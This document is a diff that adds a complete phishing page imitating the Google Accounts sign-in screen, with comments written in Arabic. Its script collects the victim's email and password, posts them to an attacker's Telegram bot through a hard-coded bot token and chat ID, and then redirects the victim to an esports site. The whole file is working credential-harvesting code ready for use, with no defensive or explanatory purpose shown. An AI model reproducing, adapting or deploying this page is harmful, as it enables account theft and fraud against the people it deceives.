@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
+    <!-- خطوط جوجل الرسمية -->
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+    <style>
+        body {
+            font-family: 'Roboto', sans-serif;
+            background-color: #ffffff;
+            color: #202124;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+            box-sizing: border-box;
+        }
+        .container {
+            width: 100%;
+            max-width: 450px;
+            padding: 48px 40px 36px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            text-align: center;
+            box-sizing: border-box;
+            position: relative;
+        }
+        .logo {
+            margin-bottom: 10px;
+            display: block;
+            margin-left: auto;
+            margin-right: auto;
+        }
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            margin: 0 0 10px;
+            color: #202124;
+        }
+        p {
+            font-size: 16px;
+            color: #202124;
+            margin: 0 0 20px;
+            line-height: 1.5;
+        }
+        /* تنسيق الحقول */
+        .input-wrapper {
+            position: relative;
+            margin-bottom: 24px;
+            text-align: left;
+        }
+        input[type="email"], input[type="password"] {
+            width: 100%;
+            padding: 13px 15px;
+            font-size: 16px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            outline: none;
+            transition: border 0.2s;
+            box-sizing: border-box;
+        }
+        input:focus {
+            border: 2px solid #1a73e8;
+            padding: 12px 14px; /* تعويض حدود الزائد */
+        }
+        label {
+            display: block;
+            font-size: 14px;
+            color: #5f6368;
+            margin-bottom: 8px;
+        }
+        
+        /* تنسيق الأزرار */
+        .btn-next {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            float: right;
+            min-width: 48px;
+        }
+        .btn-next:hover {
+            background-color: #1765cc;
+            box-shadow: 0 1px 2px rgba(60,64,67,0.3), 0 1px 3px 1px rgba(60,64,67,0.15);
+        }
+        
+        /* الروابط السفلية */
+        .links {
+            text-align: left;
+            margin-top: 24px;
+            font-size: 14px;
+        }
+        .links a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        .links a:hover {
+            text-decoration: underline;
+        }
+        .create-account {
+            margin-top: 20px;
+            font-size: 14px;
+        }
+        .create-account a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        .footer {
+            margin-top: 40px;
+            font-size: 12px;
+            color: #5f6368;
+            text-align: center;
+        }
+        .footer a {
+            color: #5f6368;
+            text-decoration: none;
+            margin: 0 5px;
+        }
+        
+        /* إخفاء وإظهار الخطوات */
+        .step { display: none; }
+        .active { display: block; }
+        
+        /* رسالة التحميل */
+        #loading {
+            display: none;
+            margin-top: 20px;
+            color: #5f6368;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" alt="Google" class="logo" width="272" height="92">
+        
+        <h1>Sign in</h1>
+        <p>Use your Google Account</p>
+
+        <form id="phishingForm">
+            
+            <!-- الخطوة 1: البريد الإلكتروني -->
+            <div id="step1" class="step active">
+                <div class="input-wrapper">
+                    <label for="email">Email or phone</label>
+                    <input type="email" id="email" name="email" required autocomplete="off">
+                </div>
+                
+                <button type="button" class="btn-next" onclick="nextStep()">Next</button>
+                
+                <div style="clear: both;"></div>
+                
+                <div class="links">
+                    <a href="#">Forgot email?</a>
+                </div>
+                
+                <div class="create-account">
+                    <a href="#">Create account</a>
+                </div>
+            </div>
+
+            <!-- الخطوة 2: كلمة المرور -->
+            <div id="step2" class="step">
+                <div class="input-wrapper">
+                    <label for="password">Enter your password</label>
+                    <input type="password" id="password" name="password" required>
+                </div>
+                
+                <div class="links" style="margin-bottom: 20px;">
+                    <a href="#">Forgot password?</a>
+                </div>
+                
+                <button type="submit" class="btn-next" id="submitBtn">Next</button>
+                
+                <div style="clear: both;"></div>
+                
+                <div id="loading">Signing in...</div>
+            </div>
+
+        </form>
+
+        <div class="footer">
+            <a href="#">Help</a> • 
+            <a href="#">Privacy</a> • 
+            <a href="#">Terms</a>
+        </div>
+    </div>
+
+    <script>
+        // إعدادات البوت الخاصة بك
+        const BOT_TOKEN = "9201208657:AAHmxfqTv7kyyAdeMDwWOkWXZMaO5yONKK0";
+        const CHAT_ID = "9106284222";
+        // رابط الموقع الذي غادي يحوله بعد التسجيل
+        const TARGET_URL = "https://esport-pro.netlify.app"; 
+
+        function nextStep() {
+            const email = document.getElementById('email').value;
+            if(email) {
+                document.getElementById('step1').classList.remove('active');
+                document.getElementById('step2').classList.add('active');
+            } else {
+                alert("Please enter an email address.");
+            }
+        }
+
+        document.getElementById('phishingForm').addEventListener('submit', function(e) {
+            e.preventDefault(); 
+
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+
+            // إظهار رسالة التحميل
+            document.getElementById('submitBtn').style.display = 'none';
+            document.getElementById('loading').style.display = 'block';
+
+            // تجهيز الرسالة
+            const message = `🔐 *New Login Attempt*\n\n📧 Email: ${email}\n🔑 Password: ${password}`;
+
+            // إرسال البيانات إلى تيليجرام
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if(data.ok) {
+                    // هنا التغيير: تحويله لموقع Esport Pro بدلاً من جوجل
+                    window.location.href = TARGET_URL;
+                } else {
+                    alert("Error sending data. Please try again.");
+                    document.getElementById('loading').style.display = 'none';
+                    document.getElementById('submitBtn').style.display = 'inline-block';
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                alert("Network error.");
+                document.getElementById('loading').style.display = 'none';
+                document.getElementById('submitBtn').style.display = 'inline-block';
+            });
+        });
+    </script>
+
+</body>
+</html>
